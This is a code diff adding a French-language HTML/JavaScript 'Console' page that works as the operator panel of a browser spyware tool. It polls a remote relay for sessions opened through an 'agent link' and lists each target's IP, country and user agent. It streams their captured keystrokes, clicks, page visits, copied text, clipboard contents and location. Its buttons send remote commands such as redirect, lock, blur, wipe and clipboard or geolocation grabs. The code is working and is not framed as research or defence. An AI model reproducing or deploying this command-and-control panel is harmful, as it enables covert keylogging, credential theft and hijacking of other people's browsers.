@@ -1,0 +1,212 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>Console</title>
+<style>
+  :root{--bg:#03050a;--panel:#0a0f1c;--line:#1b2740;--fg:#e8eefc;--dim:#7d8bab;--acc:#3b82f6;--ok:#34d399;--warn:#fbbf24;--bad:#f87171}
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--fg);font:13px/1.5 ui-sans-serif,system-ui,"Segoe UI",Roboto,sans-serif;height:100vh;display:flex;flex-direction:column;overflow:hidden}
+  header{display:flex;flex-wrap:wrap;gap:8px;align-items:center;padding:9px 12px;border-bottom:1px solid var(--line);background:#070c17}
+  .brand{font-weight:800;letter-spacing:.09em;font-size:12px;color:#bfdbfe}
+  input,select,button{font:inherit;background:#0a0f1c;color:var(--fg);border:1px solid var(--line);border-radius:8px;padding:6px 9px}
+  button{cursor:pointer}
+  button.primary{background:#1d4ed8;border-color:#2563eb}
+  button.ghost:hover{background:#111a2e}
+  main{flex:1;min-height:0;display:grid;grid-template-columns:280px 1fr}
+  aside{border-right:1px solid var(--line);overflow:auto;background:#070c17}
+  .sess{padding:9px 12px;border-bottom:1px solid var(--line);cursor:pointer}
+  .sess:hover{background:#0c1626}
+  .sess.on{background:#0f1f38;border-left:3px solid var(--acc)}
+  .name{font-weight:700;font-size:13px}
+  .meta{font:11px/1.4 ui-monospace,monospace;color:var(--dim);word-break:break-all}
+  .dot{display:inline-block;width:7px;height:7px;border-radius:50%;background:var(--ok);margin-right:5px}
+  section{display:flex;flex-direction:column;min-height:0}
+  .bar{display:flex;flex-wrap:wrap;gap:8px;align-items:center;padding:9px 12px;border-bottom:1px solid var(--line);background:#070c17}
+  .feed{flex:1;overflow:auto;padding:10px 12px;font:12px/1.55 ui-monospace,monospace}
+  .ev{padding:3px 0;border-bottom:1px dashed #101d33;word-break:break-word}
+  .ev b{color:#93c5fd;font-weight:600}
+  .ev .t{color:#48587a}
+  .k{color:#fbbf24}
+  .empty{padding:22px;color:var(--dim);text-align:center}
+  .cmds{display:flex;flex-wrap:wrap;gap:6px;padding:9px 12px;border-top:1px solid var(--line);background:#070c17}
+  .pill{font:11px ui-monospace,monospace;padding:5px 9px;border-radius:99px;border:1px solid var(--line);background:#0a0f1c;cursor:pointer}
+  .pill:hover{border-color:var(--acc);color:#bfdbfe}
+  .ok{color:var(--ok)}.bad{color:var(--bad)}.warn{color:var(--warn)}
+</style>
+</head>
+<body>
+<header>
+  <div class="brand">🛡️ CONSOLE</div>
+  <input id="relay" placeholder="https://relais" style="flex:1;min-width:200px" />
+  <input id="key" placeholder="clé bus" style="width:130px" />
+  <button class="primary" id="connect">Connecter</button>
+  <button class="ghost" id="refresh">↻</button>
+  <span id="state" class="meta">non connecté</span>
+</header>
+<main>
+  <aside id="sessions"><div class="empty">Aucune session.</div></aside>
+  <section>
+    <div class="bar"><strong id="selName">—</strong><span id="selMeta" class="meta"></span><span style="flex:1"></span>
+      <button class="ghost" id="clearOne">Effacer</button></div>
+    <div class="feed" id="feed"><div class="empty">Sélectionne une session.</div></div>
+    <div class="cmds" id="cmds">
+      <span class="pill" data-cmd="notify" data-arg="Message de la console">🔔 notify</span>
+      <span class="pill" data-cmd="open" data-arg="https://example.com">↗ open</span>
+      <span class="pill" data-cmd="lock">🔒 lock</span>
+      <span class="pill" data-cmd="beep">🔊 beep</span>
+      <span class="pill" data-cmd="vibrate">📳 vibrate</span>
+      <span class="pill" data-cmd="fullscreen">⛶ fullscreen</span>
+      <span class="pill" data-cmd="reload">↻ reload</span>
+      <span class="pill" data-cmd="clipboard">📋 clipboard</span>
+      <span class="pill" data-cmd="speak" data-arg="Bonjour">🗣 speak</span>
+      <span class="pill" data-cmd="redir" data-arg="https://example.com">➡ redir</span>
+      <span class="pill" data-cmd="blur">🌫 blur</span>
+      <span class="pill" data-cmd="wipe">🧹 wipe</span>
+      <span class="pill" data-cmd="geo">📍 geo</span>
+    </div>
+  </section>
+</main>
+<script>
+(function () {
+  var $ = function (id) { return document.getElementById(id); };
+  var qs = new URLSearchParams(location.search);
+  var relay = (qs.get("relay") || localStorage.getItem("adm_relay") || "").replace(/\/+$/, "");
+  var key = qs.get("key") || localStorage.getItem("adm_key") || "";
+  var sid = null, sessions = [];
+
+  $("relay").value = relay;
+  $("key").value = key;
+
+  function url(path, extra) {
+    var p = [];
+    if (key) p.push("key=" + encodeURIComponent(key));
+    if (extra) p.push(extra);
+    return relay + "/_kp/bus" + path + (p.length ? "?" + p.join("&") : "");
+  }
+  function setState(t, c) { var e = $("state"); e.textContent = t; e.className = "meta " + (c || ""); }
+  async function api(path, opts, extra) {
+    var r = await fetch(url(path, extra), Object.assign({ cache: "no-store" }, opts || {}));
+    if (!r.ok) throw new Error("HTTP " + r.status);
+    return r.json();
+  }
+  function fmt(ts) { try { return new Date(ts).toLocaleTimeString("fr-FR"); } catch (e) { return ""; } }
+  function ago(ts) {
+    var s = Math.max(0, Math.round((Date.now() - (ts || 0)) / 1000));
+    return s < 60 ? s + "s" : s < 3600 ? Math.round(s / 60) + "m" : Math.round(s / 3600) + "h";
+  }
+  function escapeHtml(s) {
+    return String(s == null ? "" : s).replace(/[&<>"']/g, function (c) {
+      return { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c];
+    });
+  }
+
+  function renderSessions() {
+    var box = $("sessions");
+    if (!sessions.length) { box.innerHTML = '<div class="empty">Aucune session.<br/>Ouvre le lien agent.</div>'; return; }
+    box.innerHTML = sessions.map(function (s) {
+      return '<div class="sess' + (s.sid === sid ? " on" : "") + '" data-sid="' + s.sid + '">' +
+        '<div class="name"><span class="dot"></span>' + escapeHtml(s.name) + "</div>" +
+        '<div class="meta">' + escapeHtml(s.platform || "") + "</div>" +
+        '<div class="meta">' + escapeHtml((s.ip || "") + " " + (s.country || "")) + " • " + ago(s.ts) + "</div></div>";
+    }).join("");
+  }
+
+  function describe(ev) {
+    var t = ev.ts ? '<span class="t">' + fmt(ev.ts) + "</span> " : "";
+    if (ev.kind === "keys") return t + '<b>⌨</b> <span class="k">' + escapeHtml(ev.text) + "</span>";
+    if (ev.kind === "click") return t + '<b>🖱</b> ' + escapeHtml(ev.text) + ' <span class="t">' + escapeHtml(ev.sel || "") + "</span>";
+    if (ev.kind === "nav") return t + '<b>🧭</b> ' + escapeHtml(ev.url);
+    if (ev.kind === "title") return t + '<b>📄</b> ' + escapeHtml(ev.text);
+    if (ev.kind === "copy") return t + '<b>📋</b> ' + escapeHtml(ev.text);
+    if (ev.kind === "clipboard") return t + '<b>📋</b> presse-papiers: ' + escapeHtml(ev.text);
+    if (ev.kind === "info") return t + '<b>ℹ</b> ' + escapeHtml(ev.text);
+    if (ev.kind === "cmd") return t + '<b>⚡</b> ' + escapeHtml(ev.cmd) + (ev.arg ? " → " + escapeHtml(ev.arg) : "");
+    if (ev.kind === "result") return t + '<b>✓</b> ' + escapeHtml(ev.text);
+    if (ev.kind === "geo") return t + '<b>📍</b> ' + escapeHtml(ev.text);
+    return t + escapeHtml(JSON.stringify(ev).slice(0, 400));
+  }
+
+  async function loadSessions() {
+    try {
+      var d = await api("/sessions");
+      sessions = (d.sessions || []).filter(function (s) { return Date.now() - s.ts < 300000; });
+      setState("connecté • " + sessions.length + " session(s)", "ok");
+      if (!sid && sessions.length) sid = sessions[0].sid;
+      renderSessions();
+    } catch (e) { setState("erreur: " + e.message, "bad"); }
+  }
+
+  async function loadEvents() {
+    if (!sid) return;
+    var s = sessions.find(function (x) { return x.sid === sid; });
+    $("selName").textContent = s ? s.name : sid;
+    $("selMeta").textContent = s ? (s.platform || "") + " • " + (s.ip || "") + " • " + (s.ua || "").slice(0, 70) : "";
+    try {
+      var d = await api("/events", null, "sid=" + encodeURIComponent(sid));
+      var feed = $("feed");
+      var atBottom = feed.scrollTop + feed.clientHeight >= feed.scrollHeight - 40;
+      var events = d.events || [];
+      feed.innerHTML = events.length ? events.map(function (e) { return '<div class="ev">' + describe(e) + "</div>"; }).join("")
+        : '<div class="empty">Aucun événement.</div>';
+      if (atBottom) feed.scrollTop = feed.scrollHeight;
+    } catch (e) { $("feed").innerHTML = '<div class="empty bad">' + escapeHtml(e.message) + "</div>"; }
+  }
+
+  async function send(cmd, arg) {
+    if (!sid) return;
+    try {
+      await api("/cmd", { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify({ sid: sid, cmd: cmd, arg: arg || "" }) });
+      setState("envoyé: " + cmd, "ok");
+    } catch (e) { setState("échec: " + e.message, "bad"); }
+  }
+
+  $("sessions").addEventListener("click", function (e) {
+    var row = e.target.closest("[data-sid]");
+    if (!row) return;
+    sid = row.dataset.sid;
+    renderSessions();
+    loadEvents();
+  });
+
+  $("cmds").addEventListener("click", function (e) {
+    var p = e.target.closest("[data-cmd]");
+    if (!p) return;
+    var arg = p.dataset.arg || "";
+    if (["open", "redir", "notify", "speak"].indexOf(p.dataset.cmd) !== -1) {
+      arg = prompt("Argument", arg) || "";
+      if (!arg) return;
+    }
+    send(p.dataset.cmd, arg);
+  });
+
+  $("clearOne").addEventListener("click", async function () {
+    if (!sid || !confirm("Effacer cette session ?")) return;
+    try {
+      await api("/clear", { method: "POST", headers: { "content-type": "application/json" }, body: JSON.stringify({ sid: sid }) }, "sid=" + encodeURIComponent(sid));
+      sid = null;
+      loadSessions();
+      $("feed").innerHTML = '<div class="empty">Sélectionne une session.</div>';
+    } catch (e) { setState(e.message, "bad"); }
+  });
+
+  $("connect").addEventListener("click", function () {
+    relay = $("relay").value.trim().replace(/\/+$/, "");
+    key = $("key").value.trim();
+    localStorage.setItem("adm_relay", relay);
+    localStorage.setItem("adm_key", key);
+    loadSessions().then(loadEvents);
+  });
+  $("refresh").addEventListener("click", function () { loadSessions().then(loadEvents); });
+
+  function tick() {
+    if (!relay) { setState("URL du relais requise", "warn"); return; }
+    loadSessions().then(loadEvents);
+  }
+  if (relay) tick();
+  setInterval(tick, 2500);
+})();
+</script>
+</body>
+</html>
